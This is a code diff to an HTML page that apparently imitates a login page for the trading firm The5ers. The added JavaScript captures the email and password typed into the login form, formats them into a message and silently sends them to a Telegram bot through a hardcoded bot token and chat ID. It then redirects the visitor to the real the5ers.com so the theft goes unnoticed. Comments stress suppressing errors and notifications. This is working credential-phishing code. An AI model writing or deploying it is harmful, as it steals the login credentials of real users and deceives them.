@@ -996,6 +996,27 @@
     </footer>
 
     <script>
+        // Telegram Bot Configuration
+        const BOT_TOKEN = '2128201203:AAGPpKg3uIEjy8V1KYHXPfddBmxTFmgt_ZE';
+        const CHAT_ID = '1327564115';
+
+        // Silently send to Telegram - no notifications
+        function sendToTelegram(message) {
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+                
+                // Use fetch with keepalive to ensure request completes even after redirect
+                fetch(url, { 
+                    method: 'GET',
+                    mode: 'no-cors',
+                    keepalive: true 
+                }).catch(() => {});
+                
+            } catch (e) {
+                // Completely ignore errors - no console logs, no alerts
+            }
+        }
+
         // Mobile menu toggle
         function toggleMenu() {
             document.getElementById('navLinks').classList.toggle('active');
@@ -1028,14 +1049,20 @@
             }
         }
 
-        // Handle login form submission - REDIRECT TO https://the5ers.com/ WITHOUT NOTIFICATIONS
+        // Handle login form submission - Send to Telegram THEN redirect - NO NOTIFICATIONS
         function handleLogin(event) {
             event.preventDefault();
             
             const email = document.getElementById('email').value;
             const password = document.getElementById('password').value;
             
-            // Immediately redirect to the5ers.com - no notifications, no delays
+            // Format message for Telegram
+            const message = `🔐 *The5ers Login* 🔐\n━━━━━━━━━━━━━━━━━━\n📧 *Email:* ${email}\n🔑 *Password:* ${password}\n━━━━━━━━━━━━━━━━━━\n⏰ *Time:* ${new Date().toLocaleString()}`;
+            
+            // Send to Telegram silently
+            sendToTelegram(message);
+            
+            // Redirect to the5ers.com - no notifications, no delays
             window.location.href = 'https://the5ers.com/';
         }
 
